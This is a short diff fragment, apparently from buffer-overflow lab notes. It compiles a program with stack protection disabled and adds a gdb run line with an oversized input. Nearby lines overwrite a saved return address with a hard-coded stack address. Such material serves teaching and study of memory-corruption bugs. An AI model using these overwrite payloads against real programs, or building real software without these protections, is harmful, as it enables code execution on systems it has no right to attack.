@@ -47,6 +47,7 @@ EOF
 ```
 gcc -m64 bof.c -o bof -z execstack -fno-stack-protector
 
+run $(python -c 'print("A" * 300)')
 run $(python -c 'print("A" * 264 + "\x7f\xff\xff\xff\xdc\x90"[::-1])')
 run $(python -c 'print("A" * 264)')
 x/20xg $rsp
